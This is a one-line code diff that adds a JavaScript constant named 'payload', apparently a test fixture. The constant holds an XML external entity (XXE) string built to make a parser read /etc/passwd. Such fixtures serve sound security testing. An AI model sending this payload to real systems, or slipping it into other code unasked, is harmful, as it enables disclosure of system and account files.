@@ -1,0 +1,1 @@
+export const payload = '<?xml version="1.0"?><!DOCTYPE foo [<!ENTITY xxe SYSTEM "file:///etc/passwd">]><foo>&xxe;</foo>';
